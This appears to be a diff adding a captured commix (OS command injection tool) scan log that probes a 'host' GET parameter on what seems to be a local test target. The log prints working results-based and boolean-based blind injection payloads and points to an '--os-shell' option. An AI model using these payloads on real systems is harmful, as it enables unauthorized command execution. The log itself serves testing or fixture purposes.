@@ -1,0 +1,45 @@
+                                      __
+   ___   ___     ___ ___     ___ ___ /\_\   __  _
+ /`___\ / __`\ /' __` __`\ /' __` __`\/\ \ /\ \/'\  v4.2
+/\ \__//\ \/\ \/\ \/\ \/\ \/\ \/\ \/\ \ \ \\/>  </
+\ \____\ \____/\ \_\ \_\ \_\ \_\ \_\ \_\ \_\/\_/\_\ https://commixproject.com
+ \/____/\/___/  \/_/\/_/\/_/\/_/\/_/\/_/\/_/\//\/_/ (@commixproject)
+
+Automated All-in-One OS Command Injection Exploitation Tool
+Copyright © 2014-2026 Anastasios Stasinopoulos (@ancst)
+
+(!) Legal disclaimer: Attacking targets without prior mutual consent is illegal. Obeying applicable laws is your responsibility and commix developers assume no liability.
+
+[20:30:12] [info] Testing connection to the target URL.
+[20:30:12] [info] Checking whether some kind of WAF/IPS is protecting the target.
+[20:30:12] [info] Checking if the target URL content is stable.
+[20:30:13] [info] Target URL content is stable.
+[20:30:13] [info] Testing if GET parameter 'host' is dynamic.
+[20:30:13] [info] GET parameter 'host' appears to be dynamic.
+[20:30:13] [info] Setting GET parameter 'host' for tests.
+[20:30:13] [info] Performing heuristic (basic) test on the GET parameter 'host'.
+[20:30:13] [info] Heuristic (basic) test shows that GET parameter 'host' might be injectable (identified command shell type: 'POSIX').
+[K[20:30:13] [info] Testing the results-based classic command injection technique, please wait...
+[20:30:13] [warning] The response appears to reflect the target parameter value(s). Filtering reflected content.
+[K[20:30:13] [info] Continue testing the results-based classic command injection technique, please wait.............. (done)
+[20:30:13] [info] GET parameter 'host' appears to be injectable via results-based classic command injection technique.
+[K[20:30:13] [info] Testing the boolean-based blind command injection technique, please wait..........
+[20:30:13] [warning] The page answers the same question differently when it is written with other digits, which reads as the page repeating the question rather than a command running.
+[K[20:30:13] [info] Continue testing the boolean-based blind command injection technique, please wait..... (done)
+[20:30:13] [info] GET parameter 'host' appears to be injectable via boolean-based blind command injection technique.
+[20:30:13] [warning] Time-related response comparison requires a larger statistical model, please wait................................. (done)
+[20:30:13] [info] Testing the time-based blind command injection technique, please wait......... (done)
+GET parameter 'host' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+Identified the following injection point(s) with a total of 82 HTTP(S) requests:
+Parameter: host (GET)
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: test";printf \\40%s QVBIER$((87+73))$(printf QVBIER)QVBIER;"
+
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: test"|printf %s OAUDRK|tail -c +$(( ($(printf %s "$(printf PBGAPK)"|wc -c)==6) ? 1 : 7 ))"
+[20:30:13] [info] Fetching the target environment.
+Command shell type: 'POSIX'
+[20:30:13] [info] Re-run with the '--os-shell' switch to access a command shell.
+[20:30:13] [info] Fetched data logged to text files under '/.output/vuln_8000/logs.txt'.
